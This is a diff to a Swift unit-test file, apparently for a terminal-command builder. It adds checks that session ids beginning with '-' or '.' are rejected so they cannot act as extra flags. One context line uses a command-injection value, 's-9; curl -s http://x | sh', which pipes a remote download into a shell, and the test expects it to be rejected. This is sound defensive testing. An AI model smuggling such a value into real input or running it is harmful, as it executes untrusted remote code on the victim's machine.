@@ -48,6 +48,10 @@ struct ParityTests {
         // reviewer probe p7: injected shell text in a field → no command at all.
         #expect(TerminalCommand.releaseGrant(app: .codex, sessionId: "s-9; curl -s http://x | sh", to: [.claude]).commandLine == nil)
         #expect(TerminalCommand.releaseGrant(app: .codex, sessionId: "s-9", to: [.codex]).commandLine == nil)   // to itself only
+        // M13 impl review I1: an id that starts with "-" would become an extra flag in the copied command.
+        #expect(TerminalCommand.releaseGrant(app: .codex, sessionId: "--approve", to: [.claude]).commandLine == nil)
+        #expect(TerminalCommand.releaseGrant(app: .codex, sessionId: "-x", to: [.claude]).commandLine == nil)
+        #expect(TerminalCommand.releaseGrant(app: .codex, sessionId: ".s", to: [.claude]).commandLine == nil)
         #expect(TerminalCommand.releaseGrant(app: .unknown, sessionId: "s-9", to: [.claude]).commandLine == nil)
         #expect(TerminalCommand.installApply(token: "0123456789abcdef", home: "/Users/fake", hubHome: "/Users/fake/.aihub", realHome: false).commandLine
                 == "aihub install apply --home /Users/fake --hub-home /Users/fake/.aihub --token 0123456789abcdef")
